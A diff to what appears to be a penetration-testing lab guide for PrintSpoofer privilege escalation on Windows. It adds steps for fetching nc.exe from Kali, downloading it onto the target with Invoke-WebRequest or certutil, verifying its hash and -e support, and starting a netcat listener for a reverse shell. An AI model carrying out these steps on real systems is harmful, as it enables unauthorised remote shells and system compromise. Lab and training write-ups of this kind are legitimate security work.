@@ -1888,9 +1888,50 @@ if exist "<NC_PATH>" (echo FOUND) else (echo NOT FOUND)
 "<NC_PATH>" -h
 ```
 
-If the file is absent, stop this branch. Do not substitute a guessed path. If it
-exists and its hash matches the reviewed Kali copy, start a second listener on
-Kali:
+If the file is absent, do not substitute a guessed path. Kali's
+`windows-binaries` package provides `nc.exe`. First check the documented path:
+
+```bash
+test -f /usr/share/windows-resources/binaries/nc.exe
+file /usr/share/windows-resources/binaries/nc.exe
+sha256sum /usr/share/windows-resources/binaries/nc.exe
+```
+
+If the first command reports that the file is missing, install that package and
+repeat the three checks:
+
+```bash
+sudo apt update
+sudo apt install windows-binaries
+```
+
+Copy the verified Kali binary into the directory already served for
+PrintSpoofer, then record the hash that the target copy must match:
+
+```bash
+cp /usr/share/windows-resources/binaries/nc.exe ~/printspoofer-transfer/nc.exe
+sha256sum ~/printspoofer-transfer/nc.exe
+```
+
+Leave the existing Python HTTP server running. From PowerShell on the target,
+download the file to the full `<NC_PATH>` destination and print its hash:
+
+```powershell
+Invoke-WebRequest -UseBasicParsing -Uri 'http://<KALI_IP>:<HTTP_PORT>/nc.exe' -OutFile '<NC_PATH>'
+(Get-FileHash -LiteralPath '<NC_PATH>' -Algorithm SHA256).Hash
+& '<NC_PATH>' -h
+```
+
+From CMD on the target:
+
+```cmd
+%SystemRoot%\System32\certutil.exe -urlcache -split -f "http://<KALI_IP>:<HTTP_PORT>/nc.exe" "<NC_PATH>"
+%SystemRoot%\System32\certutil.exe -hashfile "<NC_PATH>" SHA256
+"<NC_PATH>" -h
+```
+
+Do not continue unless the target SHA-256 exactly matches the Kali value and
+the help output confirms support for `-e`. Then start a second listener on Kali:
 
 ```bash
 rlwrap nc -lvnp <SYSTEM_PORT>
@@ -1917,6 +1958,7 @@ you staged them.
 | Controller machine account | **WIN-01**; it is not SYSTEM. |
 | Spooler is not running or the binary architecture does not match | **PAUSE-COVERAGE**. |
 | Downloaded hash differs from the Kali hash | Delete the target copy and transfer it again; do not execute it. |
+| `nc.exe` is absent on both systems or its target hash differs | Install or transfer it as above; do not launch PrintSpoofer yet. |
 | Alternating prompts after `-i` | Stop using the mixed channel and create the separate callback above without `-i`. |
 | Separate callback reports SYSTEM on the assigned host | **WIN-01**. |
 | No changed child | **WIN-02**. |
